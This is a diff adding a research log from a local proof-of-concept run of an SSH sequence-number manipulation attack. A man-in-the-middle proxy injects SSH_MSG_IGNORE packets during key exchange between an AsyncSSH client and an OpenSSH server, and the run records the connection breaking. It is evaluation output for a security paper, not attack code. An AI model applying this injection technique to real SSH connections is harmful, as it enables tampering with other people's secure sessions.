@@ -1,0 +1,94 @@
+source      : logs-latest/logs/run_1_1_7.log
+run id      : run_1_1_7  (primitive_1=RcvIncrease, n=1, library_7=AsyncSSH 2.24.1)
+server      : OpenSSH 9.5p1
+outcome     : BREAK - Desynchronised; client aborts with a crypto/length error
+detail      : Max packet size exceeded
+evidence    : INFO:asyncssh:[conn=0] Sending disconnect: Max packet size exceeded (2)
+strict-KEX abort: (none in this log)
+paper symbol : ✅ (ours) / (not evaluated in the paper) (README.md table)
+------------------------------------------------------------------------------
+--- SSH sequence number manipulation techniques PoC ---
+[i] This script can be used to reproduce the evaluation results presented in section 4.1 of the paper
+[i] The script will perform the following steps:
+	 1. Start OpenSSH 9.5p1 server on port 2200
+	 2. Select and start PoC proxy on port 2201
+	 3. Select and start an SSH client to connect to the PoC proxy
+[i] All container will run in --network host to allow for easy capturing via Wireshark on the lo interface
+[i] Make sure that ports 2200 and 2201 on the host are available and can be used by the containers
+[i] Note that all PoCs available will result in the connection terminating due to sequence number mismatch
+[i] This is expected and intended behaviour as these PoCs are designed to check wrap-around detection, timeouts, ...
+[+] Starting OpenSSH 9.5p1 server on port 2200
+[i] This script supports the following sequence number manipulations as PoC:
+	1) RcvIncrease
+	2) RcvDecrease
+	3) SndIncrease
+	4) SndDecrease
+[+] Selected PoC variant: 'RcvIncrease'
+[i] This script supports the following SSH client implementations:
+	1) AsyncSSH 2.13.2
+	2) Dropbear 2022.83
+	3) libssh 0.10.5
+	4) OpenSSH 9.4p1
+	5) OpenSSH 9.5p1
+	6) PuTTY 0.79
+	7) AsyncSSH 2.24.1 (latest)
+	8) Dropbear 2026.94 (latest)
+	9) libssh 0.12.2 (latest)
+	10) OpenSSH 10.6p2 (latest)
+	11) PuTTY 0.85 (latest)
+[+] Selected client implementation: 'AsyncSSH 2.24.1'
+--- Proof of Concept for RcvIncrease technique ---
+[+] WARNING: Connection failure will occur, this is expected as sequence numbers will not match.
+[+] MitM Proxy started. Listening on ('0.0.0.0', 2201) for incoming connections...
+/usr/src/app/simple_client.py:31: DeprecationWarning: There is no current event loop
+  asyncio.get_event_loop().run_until_complete(
+DEBUG:asyncio:Using selector: EpollSelector
+INFO:asyncssh:Host canonicalization disabled
+INFO:asyncssh:Opening SSH connection to 127.0.0.1, port 2201
+[+] Accepted connection from: ('127.0.0.1', 60998)
+[+] Establishing new target connection to ('127.0.0.1', 2200).
+[+] Spawning new forwarding threads to handle client connection.
+INFO:asyncssh:[conn=0] Connected to SSH server at 127.0.0.1, port 2201
+INFO:asyncssh:[conn=0]   Local address: 127.0.0.1, port 60998
+INFO:asyncssh:[conn=0]   Peer address: 127.0.0.1, port 2201
+DEBUG:asyncssh:[conn=0] Sending version SSH-2.0-AsyncSSH_2.24.1
+DEBUG:asyncssh:[conn=0] Received version SSH-2.0-OpenSSH_9.5
+DEBUG:asyncssh:[conn=0] Requesting key exchange
+DEBUG:asyncssh:[conn=0]   Key exchange algs: mlkem768x25519-sha256,mlkem768nistp256-sha256,mlkem1024nistp384-sha384,curve25519-sha256,curve25519-sha256@libssh.org,curve448-sha512,ecdh-sha2-nistp521,ecdh-sha2-nistp384,ecdh-sha2-nistp256,ecdh-sha2-1.3.132.0.10,diffie-hellman-group-exchange-sha256,diffie-hellman-group14-sha256,diffie-hellman-group15-sha512,diffie-hellman-group16-sha512,diffie-hellman-group17-sha512,diffie-hellman-group18-sha512,diffie-hellman-group14-sha256@ssh.com,diffie-hellman-group14-sha1,rsa2048-sha256,ext-info-c,kex-strict-c-v00@openssh.com
+DEBUG:asyncssh:[conn=0]   Host key algs: rsa-sha2-256,rsa-sha2-512,ssh-rsa-sha224@ssh.com,ssh-rsa-sha256@ssh.com,ssh-rsa-sha384@ssh.com,ssh-rsa-sha512@ssh.com,ssh-rsa
+DEBUG:asyncssh:[conn=0]   Encryption algs: chacha20-poly1305@openssh.com,aes256-gcm@openssh.com,aes128-gcm@openssh.com,aes256-ctr,aes192-ctr,aes128-ctr
+DEBUG:asyncssh:[conn=0]   MAC algs: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1,hmac-sha256-2@ssh.com,hmac-sha224@ssh.com,hmac-sha256@ssh.com,hmac-sha384@ssh.com,hmac-sha512@ssh.com
+DEBUG:asyncssh:[conn=0]   Compression algs: none
+DEBUG:asyncssh:[conn=0] Received key exchange request
+DEBUG:asyncssh:[conn=0]   Key exchange algs: sntrup761x25519-sha512@openssh.com,curve25519-sha256,curve25519-sha256@libssh.org,ecdh-sha2-nistp256,ecdh-sha2-nistp384,ecdh-sha2-nistp521,diffie-hellman-group-exchange-sha256,diffie-hellman-group16-sha512,diffie-hellman-group18-sha512,diffie-hellman-group14-sha256
+DEBUG:asyncssh:[conn=0]   Host key algs: rsa-sha2-512,rsa-sha2-256
+DEBUG:asyncssh:[conn=0]   Client to server:
+DEBUG:asyncssh:[conn=0]     Encryption algs: chacha20-poly1305@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr,aes128-gcm@openssh.com,aes256-gcm@openssh.com
+DEBUG:asyncssh:[conn=0]     MAC algs: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
+DEBUG:asyncssh:[conn=0]     Compression algs: none,zlib@openssh.com
+DEBUG:asyncssh:[conn=0]   Server to client:
+DEBUG:asyncssh:[conn=0]     Encryption algs: chacha20-poly1305@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr,aes128-gcm@openssh.com,aes256-gcm@openssh.com
+DEBUG:asyncssh:[conn=0]     MAC algs: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
+DEBUG:asyncssh:[conn=0]     Compression algs: none,zlib@openssh.com
+DEBUG:asyncssh:[conn=0] Beginning key exchange
+DEBUG:asyncssh:[conn=0]   Key exchange alg: curve25519-sha256
+[+] SSH_MSG_NEWKEYS sent by server identified!
+[+] Injecting 1 SSH_MSG_IGNORE messages to increase C.Rcv by 1!
+DEBUG:asyncssh:[conn=0]   Client to server:
+DEBUG:asyncssh:[conn=0]     Encryption alg: chacha20-poly1305@openssh.com
+DEBUG:asyncssh:[conn=0]     MAC alg: chacha20-poly1305@openssh.com
+DEBUG:asyncssh:[conn=0]     Compression alg: none
+DEBUG:asyncssh:[conn=0]   Server to client:
+DEBUG:asyncssh:[conn=0]     Encryption alg: chacha20-poly1305@openssh.com
+DEBUG:asyncssh:[conn=0]     MAC alg: chacha20-poly1305@openssh.com
+DEBUG:asyncssh:[conn=0]     Compression alg: none
+DEBUG:asyncssh:[conn=0] Requesting service ssh-userauth
+DEBUG:asyncssh:[conn=0] Completed key exchange
+INFO:asyncssh:[conn=0] Sending disconnect: Max packet size exceeded (2)
+INFO:asyncssh:[conn=0] Connection failure: Max packet size exceeded
+INFO:asyncssh:[conn=0] Aborting connection
+Connecting to 127.0.0.1:2201 as victim
+SSH connection failed: Max packet size exceeded
+[!] Sockets closed by another thread. Terminating pipe_socket_stream thread.
+[+] Client terminated, PoC done
+[+] Stopping any remaining artifact containers
